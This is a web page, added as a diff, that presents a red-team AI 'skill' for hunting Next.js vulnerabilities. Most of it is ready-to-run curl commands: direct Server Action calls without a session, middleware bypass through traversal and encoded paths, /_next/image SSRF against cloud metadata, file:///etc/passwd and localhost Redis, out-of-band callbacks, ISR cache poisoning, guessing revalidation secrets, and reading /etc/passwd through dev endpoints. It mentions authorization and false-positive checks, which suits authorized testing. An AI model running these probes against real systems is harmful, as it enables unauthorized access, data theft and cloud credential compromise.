@@ -1,0 +1,175 @@
+<!doctype html>
+<html lang="zh-CN" data-type="software">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=5, user-scalable=yes, viewport-fit=cover">
+<meta name="description" content="Hunt Next.js specific vulnerabilities — Server Actions arbitrary function execution, Middleware auth bypass via static asset paths, ISR cache poisoning, Image Optimization SSRF (/_next/image), RSC payload leakage, getSer">
+<meta name="theme-color" content="#f8fafb">
+<meta name="page-type" content="software">
+<meta name="site-kind" content="software">
+<title>HUNT-NEXTJS — Next.js / SSR Framework Vulnerabilities · 大模型技能合集</title>
+<link rel="stylesheet" href="../../assets/styles.css?v=9c14ac647d46">
+<link rel="icon" href="../../assets/favicon.png" type="image/png">
+<script defer src="../../assets/app.js?v=c4c67a4ad2ea"></script>
+</head>
+<body data-page="">
+<a class="skip" href="#main">跳到主要内容</a>
+<header class="topbar"><div class="wrap header-inner">
+<a class="brand" href="../../"><span class="logo" aria-hidden="true"><i></i></span>大模型技能合集</a>
+<nav class="site-nav" aria-label="主导航"><a href="../../">本周精选</a><a href="../../catalog/">技能库</a><a href="../../guide/">使用方法</a></nav>
+</div></header>
+<main id="main"><p id="copy-status" class="sr-only" aria-live="polite"></p>
+<div class="wrap narrow content-page">
+<a class="back" href="../../catalog/?repo=uphiago%2Frecon-skills">浏览同仓库技能</a>
+<section class="detail-head">
+<h1>HUNT-NEXTJS — Next.js / SSR Framework Vulnerabilities</h1>
+<p class="lede">Hunt Next.js specific vulnerabilities — Server Actions arbitrary function execution, Middleware auth bypass via static asset paths, ISR cache poisoning, Image Optimization SSRF (/_next/image), RSC payload leakage, getSer</p>
+
+<div class="detail-actions"><button class="button button-primary" type="button" data-copy-skill-url="https://jiarus.github.io/llm-skill-room/skills/github-hunt-nextjs-c222c1ddb7/" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制给 AI</button><a class="button button-outline" download href="../../downloads/github-hunt-nextjs-c222c1ddb7-fd7e2e8105e8.zip">下载技能包</a><button class="copy-link" type="button" data-copy-skill-url="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-nextjs/SKILL.md" data-copy-success="已复制安装说明和技能地址，可粘贴给豆包或任意 AI。">复制 GitHub 原文指令</button></div>
+
+</section>
+<section class="panel detail-trend"><div class="pick-chart star-chart-detail" data-star-history="uphiago/recon-skills" data-star-count="1414" data-chart-mode="detail">
+<header class="star-chart-head"><div><h2>星标增长趋势</h2><p data-period-growth>近 30 周累计新增 Star</p></div><p class="star-chart-current"><span>当前 Star</span><strong data-current-stars>1,414</strong></p></header><svg viewBox="0 0 760 300" role="img" aria-label="uphiago/recon-skills GitHub 星标增长曲线">
+<defs><linearGradient id="star-area-f171b433" x1="0" y1="0" x2="0" y2="1"><stop offset="0%" stop-color="#4d9285" stop-opacity=".22"/><stop offset="100%" stop-color="#4d9285" stop-opacity="0"/></linearGradient></defs>
+<path class="pick-chart-track" d="M78 238H742"/>
+</svg></div></section>
+<section class="panel skill-docs" aria-labelledby="skill-docs-title">
+<header><div><p class="eyebrow">原作者说明</p><h2 id="skill-docs-title">技能详细说明</h2></div><a href="https://github.com/uphiago/recon-skills/blob/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-nextjs/SKILL.md" target="_blank" rel="noopener">查看作者原文 ↗</a></header>
+<div class="skill-doc-body"><h4>When to Use</h4><ul><li>Target runs Next.js 13/14/15 or any React SSR framework.</li></ul><h4>Prerequisites</h4><ul><li>Explicit authorization, target boundaries, and rate limits for the target.</li><li>Tooling: <code>curl</code>, <code>python3</code>.</li><li>A writable evidence directory: <code>export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot; &amp;&amp; mkdir -p &quot;$OUTPUT_DIR&quot;</code>.</li><li>For any state-changing step (writes, uploads, credential attempts), obtain explicit confirmation immediately before the command.</li></ul><h4>How to Run</h4><pre><code class="language-bash"># Set once per engagement; every step below uses these.
+TARGET=&quot;example.com&quot;   # or the engagement target
+export OUTPUT_DIR=&quot;${OUTPUT_DIR:-./output}&quot;
+
+# Confirm Next.js and get build ID
+curl --max-time 30 --connect-timeout 10 -s https://$TARGET/ | grep -Eo &#x27;&quot;buildId&quot;:&quot;[^&quot;]+&quot;&#x27;
+curl --max-time 30 --connect-timeout 10 -sI https://$TARGET/ | grep -i &quot;x-powered-by\|x-nextjs&quot;
+
+# Extract build ID for /_next/data/ paths
+BUILD_ID=$(curl --max-time 30 --connect-timeout 10 -s https://$TARGET/ | grep -Po &#x27;&quot;buildId&quot;:&quot;\K[^&quot;]+&#x27;)
+echo &quot;Build ID: $BUILD_ID&quot;
+
+# Check Next.js version via package disclosure
+curl --max-time 30 --connect-timeout 10 -s https://$TARGET/_next/static/chunks/framework*.js | grep -Eo &#x27;&quot;next&quot;:&quot;[^&quot;]+&quot;&#x27;
+
+# Source map exposure
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/_next/static/chunks/pages/index.js.map&quot; | head -5
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/_next/static/chunks/main.js.map&quot; | head -5</code></pre><h4>Procedure</h4><p>The phases below are the procedure. Keep each probe bounded (<code>--max-time</code>), record evidence beneath <code>OUTPUT_DIR</code>, and stop at the stop-conditions listed in Pitfalls.</p><h4>Crown Jewel Targets</h4><p>Next.js-specific bugs that bypass auth or reach SSRF = High/Critical.</p><p><strong>Highest-value chains:</strong></p><ul><li><strong>Server Actions auth bypass</strong> — Server Actions enforce auth client-side only → call action ID directly → unauthorized data mutation or exfil</li><li><strong>Middleware bypass via <code>/_next/static/</code></strong> — middleware skips static asset paths → protected routes accessible via <code>/_next/data/</code> IDOR</li><li><strong><code>/_next/image</code> SSRF</strong> — Image optimizer fetches attacker-controlled URL → internal network scan or cloud metadata</li><li><strong>ISR stale cache poisoning</strong> — inject malicious content into a cached page that gets served to all users</li><li><strong>RSC payload leakage</strong> — React Server Component flight data contains server-side props not meant for client</li></ul><hr><h4>Attack Surface Signals</h4><pre><code>/_next/image?url=&amp;w=&amp;q=          Image optimizer — SSRF candidate
+/_next/data/BUILD_ID/*.json      Prerendered page data — IDOR candidate
+/__nextjs_original-stack-frame   Debug stack frame endpoint
+/_next/static/chunks/            JS bundles — source map candidate
+/api/                            API routes — standard hunt surface
+__NEXT_DATA__ in HTML            SSR props leaked to client
+x-nextjs-* response headers      Confirms Next.js</code></pre><hr><h4>Phase 1 — Fingerprint &amp; Version Detection</h4><pre><code class="language-bash"># Confirm Next.js and get build ID
+curl --max-time 30 --connect-timeout 10 -s https://$TARGET/ | grep -Eo &#x27;&quot;buildId&quot;:&quot;[^&quot;]+&quot;&#x27;
+curl --max-time 30 --connect-timeout 10 -sI https://$TARGET/ | grep -i &quot;x-powered-by\|x-nextjs&quot;
+
+# Extract build ID for /_next/data/ paths
+BUILD_ID=$(curl --max-time 30 --connect-timeout 10 -s https://$TARGET/ | grep -Po &#x27;&quot;buildId&quot;:&quot;\K[^&quot;]+&#x27;)
+echo &quot;Build ID: $BUILD_ID&quot;
+
+# Check Next.js version via package disclosure
+curl --max-time 30 --connect-timeout 10 -s https://$TARGET/_next/static/chunks/framework*.js | grep -Eo &#x27;&quot;next&quot;:&quot;[^&quot;]+&quot;&#x27;
+
+# Source map exposure
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/_next/static/chunks/pages/index.js.map&quot; | head -5
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/_next/static/chunks/main.js.map&quot; | head -5</code></pre><hr><h4>Phase 2 — Server Actions Abuse</h4><pre><code class="language-bash"># Server Actions in Next.js 14+ use x-action-id or Next-Action header
+# Find action IDs in HTML source or JS bundles
+curl --max-time 30 --connect-timeout 10 -s https://$TARGET/ | grep -Eo &#x27;&quot;action&quot;:&quot;[a-f0-9]+&quot;&#x27;
+grep -r &quot;createActionURL\|$$ACTION_&quot; recon/$TARGET/ --include=&quot;*.js&quot; 2&gt;/dev/null
+
+# Call Server Action directly without auth
+curl --max-time 30 --connect-timeout 10 -s -X POST https://$TARGET/target-page \
+  -H &quot;Next-Action: ACTION_ID_HERE&quot; \
+  -H &quot;Content-Type: multipart/form-data; boundary=----&quot; \
+  -H &quot;Cookie: &quot; \
+  --data-raw $&#x27;------\r\nContent-Disposition: form-data; name=&quot;1&quot;\r\n\r\n[]\r\n------\r\n&#x27;
+
+# Test: does the action execute without a valid session?
+# If it returns data or mutates state → auth enforcement is client-side only</code></pre><hr><h4>Phase 3 — Middleware Auth Bypass</h4><pre><code class="language-bash"># Next.js middleware runs on edge runtime and may skip certain paths
+# Test protected route directly
+curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;%{http_code}&quot; https://$TARGET/admin/dashboard
+# → 200 means accessible
+
+# Test via /_next/data/ (SSG/ISR JSON) — middleware may not apply
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/_next/data/$BUILD_ID/admin/dashboard.json&quot;
+
+# Test via static asset path prefix (middleware matcher may exclude /_next/static)
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/_next/static/../admin/dashboard&quot;
+
+# Encoded path bypass
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/%5Fnext/data/$BUILD_ID/admin/users.json&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/_next/data/$BUILD_ID/..%2Fadmin%2Fusers.json&quot;</code></pre><hr><h4>Phase 4 — Image Optimization SSRF (<code>/_next/image</code>)</h4><pre><code class="language-bash"># Basic SSRF test — internal metadata
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/_next/image?url=http://169.254.169.254/latest/meta-data/&amp;w=64&amp;q=75&quot;
+
+# Protocol bypass attempts
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/_next/image?url=file:///etc/passwd&amp;w=64&amp;q=75&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/_next/image?url=http://127.0.0.1:6379/&amp;w=64&amp;q=75&quot;
+
+# OOB detection — use a UNIQUE per-test subdomain so callbacks can&#x27;t be confused
+COLLAB=&quot;http://UNIQUE.COLLAB_HOST&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/_next/image?url=$COLLAB/nextjs-ssrf&amp;w=64&amp;q=75&quot;
+# Check Interactsh/Burp Collaborator for DNS/HTTP callback on that exact subdomain</code></pre><p><strong>FALSE-POSITIVE GUARD (read before claiming SSRF):</strong> <code>/_next/image</code> only fetches URLs allowed by <code>images.remotePatterns</code> / <code>images.domains</code> in <code>next.config.js</code>. A non-whitelisted <code>url</code> returns <strong>400 by default</strong> — that is the optimizer&#x27;s normal allowlist rejection, NOT a &quot;block&quot; you bypassed. A <strong>200</strong> returns an <em>optimized image</em>, not the upstream response body, so a status code alone NEVER confirms SSRF. Confirm only via an <strong>out-of-band callback to a unique Collaborator subdomain</strong> (above), or by body-diffing a known-internal vs known-external target. Do not report on status code.</p><blockquote><p>Note: CVE-2024-34351 (Next.js SSRF, GHSA-fr5h-rqp8-mj6g, affects 13.4.0 through &lt; 14.1.1, fixed in 14.1.1) is a <strong>Server Actions</strong> SSRF — a relative redirect that trusts the <code>Host</code> header — NOT a <code>/_next/image</code> bug, and it does NOT affect Host-routed providers like Vercel. See Phase 2 for the Server Actions surface.</p></blockquote><hr><h4>Phase 5 — <code>/_next/data/</code> IDOR &amp; Data Leakage</h4><pre><code class="language-bash"># Enumerate prerendered JSON for user-specific data
+# Pattern: /_next/data/BUILD_ID/[page].json or /_next/data/BUILD_ID/[dynamic]/[id].json
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/_next/data/$BUILD_ID/profile.json&quot; \
+  -H &quot;Cookie: session=VICTIM_SESSION&quot;
+
+# Try other users&#x27; data
+for ID in 1 2 3 100 1000; do
+  curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/_next/data/$BUILD_ID/users/$ID.json&quot; | head -3
+done
+
+# Check __NEXT_DATA__ in HTML for sensitive server-side props
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/dashboard&quot; | \
+  python3 -c &quot;import sys,re,json; m=re.search(r&#x27;&lt;script id=\&quot;__NEXT_DATA__\&quot;[^&gt;]*&gt;(.*?)&lt;/script&gt;&#x27;,sys.stdin.read(),re.S); print(json.dumps(json.loads(m.group(1)),indent=2) if m else &#x27;not found&#x27;)&quot;</code></pre><hr><h4>Phase 6 — ISR Cache Poisoning</h4><pre><code class="language-bash"># ISR pages regenerate on request after revalidation period
+# If user input influences the static page content without sanitization:
+# 1. Trigger revalidation with malicious input in URL/query
+# 2. Injected content cached and served to all users
+
+# Test: does query param affect cached page content?
+# Use a UNIQUE marker (not a generic &lt;script&gt;) so a match proves YOUR input landed,
+# and confirm the response was actually CACHED + served to a DIFFERENT client.
+MARK=&quot;zqx$(date +%s)&quot;
+# 1) Poison with the marker
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/blog/test-post?preview=&lt;b&gt;$MARK&lt;/b&gt;&quot; -o /dev/null
+# 2) Re-fetch the CLEAN url (no query) from a fresh client and grep the marker.
+#    Body-diff clean-vs-poisoned and check x-nextjs-cache / age headers — a reflected
+#    marker WITHOUT proof it persists in the cache key is just reflection, not poisoning.
+curl --max-time 30 --connect-timeout 10 -si &quot;https://$TARGET/blog/test-post&quot; | grep -iE &quot;$MARK|x-nextjs-cache|age:&quot;
+
+# On-demand revalidation endpoint (if exposed)
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/api/revalidate?secret=GUESS&amp;path=/blog/test&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/api/revalidate?token=GUESS&amp;path=/admin&quot;</code></pre><hr><h4>Phase 7 — Debug &amp; Stack Frame Endpoints</h4><p><strong>Precondition:</strong> <code>__nextjs_launch-editor</code> and <code>__nextjs_original-stack-frame</code> are react-dev-overlay middleware mounted ONLY under <code>next dev</code>. A production build (<code>next build &amp;&amp; next start</code>) does not register these routes — a 404 here is the normal, expected result, not a &quot;filter&quot; you need to bypass. They are reachable ONLY in the rare misconfiguration of literally running <code>next dev</code> in production. Treat any non-404 as the real finding; do NOT report a 404/filtered response as confirmation.</p><pre><code class="language-bash"># First confirm dev mode is actually exposed (anything but 404 = dev server in prod)
+curl --max-time 30 --connect-timeout 10 -s -o /dev/null -w &quot;%{http_code}&quot; \
+  &quot;https://$TARGET/__nextjs_original-stack-frame?isServer=true&amp;errorMessage=test&quot;
+
+# Only if the above is NOT 404: the launch-editor / stack-frame endpoints can
+# reference local files (file-read surface of a dev server wrongly exposed)
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/__nextjs_launch-editor?file=../../etc/passwd&amp;line=1&quot;
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/__nextjs_original-stack-frame&quot; \
+  --data &#x27;{&quot;file&quot;:&quot;/etc/passwd&quot;,&quot;line&quot;:1,&quot;column&quot;:1}&#x27;</code></pre><hr><h4>Phase 8 — Environment Variable Leakage</h4><pre><code class="language-bash"># NEXT_PUBLIC_* vars are baked into JS bundles — grep for secrets
+curl --max-time 30 --connect-timeout 10 -s &quot;https://$TARGET/_next/static/chunks/pages/_app.js&quot; | \
+  grep -oE &quot;NEXT_PUBLIC_[A-Z_]+[&#x27;\&quot;]?\s*[:=]\s*[&#x27;\&quot;]?[^&#x27;\&quot;&amp;\s]+&quot;
+
+# Check for non-public vars accidentally exposed
+curl --max-time 30 --connect-timeout 10 -s https://$TARGET/ | python3 -c &quot;
+import sys, re, json
+m = re.search(r&#x27;__NEXT_DATA__.*?({.*?})&lt;/script&gt;&#x27;, sys.stdin.read(), re.S)
+if m:
+    d = json.loads(m.group(1))
+    print(json.dumps(d.get(&#x27;props&#x27;, {}), indent=2))
+&quot;</code></pre><hr><h4>Chain Table</h4><div class="markdown-table-wrap"><table><thead><tr><th scope="col" style="text-align:left">Next.js finding</th><th scope="col" style="text-align:left">Chain to</th><th scope="col" style="text-align:left">Impact</th></tr></thead><tbody><tr><td style="text-align:left">Server Action no auth</td><td style="text-align:left">Call privileged mutations directly</td><td style="text-align:left">Data manipulation / admin access</td></tr><tr><td style="text-align:left"><code>/_next/image</code> SSRF</td><td style="text-align:left">Cloud metadata → IAM creds</td><td style="text-align:left">Cloud compromise</td></tr><tr><td style="text-align:left"><code>/_next/data/</code> IDOR</td><td style="text-align:left">Other users&#x27; server-side props</td><td style="text-align:left">PII / token exfil</td></tr><tr><td style="text-align:left">Middleware bypass</td><td style="text-align:left">Protected admin routes</td><td style="text-align:left">Auth bypass</td></tr><tr><td style="text-align:left">Source map exposed</td><td style="text-align:left">Reconstruct TS source → find hardcoded secrets</td><td style="text-align:left">Further vulns</td></tr><tr><td style="text-align:left"><code>__NEXT_DATA__</code> leaks</td><td style="text-align:left">Server-side secrets in HTML</td><td style="text-align:left">API keys / tokens</td></tr></tbody></table></div><hr><h4>Pitfalls</h4><ul><li><strong>Next.js source maps in production</strong> — <code>.map</code> files in <code>/_next/</code> are information disclosure (source code visibility), not RCE.</li><li><strong>_next/data endpoint enumeration</strong> — build ID + data endpoints expose server-side props. Test if sensitive data passes through getServerSideProps.</li><li><strong>Middleware bypass</strong> — Next.js middleware runs on Edge. Test if <code>/api/</code> paths bypass middleware via direct access.</li><li><strong>ISR cache poisoning</strong> — Incremental Static Regeneration can be poisoned if revalidation triggers are controllable.</li></ul><hr><h4>Verification</h4><p>✅ Server Action: action executes without valid session, returns data or mutates state ✅ SSRF: DNS/HTTP callback received from <code>/_next/image</code> SSRF ✅ Middleware bypass: 200 response on protected route without auth cookie ✅ Data leak: <code>__NEXT_DATA__</code> contains non-public secrets or other users&#x27; PII</p><p><strong>Severity:</strong></p><ul><li>Server Action auth bypass → data mutation: High/Critical</li><li>Image SSRF → cloud metadata: Critical</li><li>Middleware bypass → admin panel: High</li><li>Source map exposure only: Low-Medium</li></ul><hr></div>
+</section>
+<details class="panel source-panel" id="skill-source">
+<summary>技能来源</summary>
+<dl class="metadata"><dt>来源仓库</dt><dd><a href="https://github.com/uphiago/recon-skills/tree/fd7e2e8105e8c83c5a3820bfd67082a754a69ac0/redteam/hunt-nextjs">uphiago/recon-skills</a></dd>
+<dt>技能名称</dt><dd><code>hunt-nextjs</code></dd>
+<dt>源版本</dt><dd><code>fd7e2e8105e8</code></dd>
+<dt>许可</dt><dd>MIT</dd></dl>
+<details><summary>查看文件校验值</summary><code class="checksum">SHA-256 c8342aa8c4bcc4b081b6c64a2363fe0ff111d1550c55eca76aeba341554a3c63</code></details>
+</details></div></main>
+<footer class="footer"><div class="wrap footer-inner">
+<span>大模型技能合集</span>
+<div class="footer-links"><a href="../../trending/">热门榜</a><a href="https://github.com/jiarus/llm-skill-room">源码</a></div>
+</div></footer>
+
+
+</body></html>
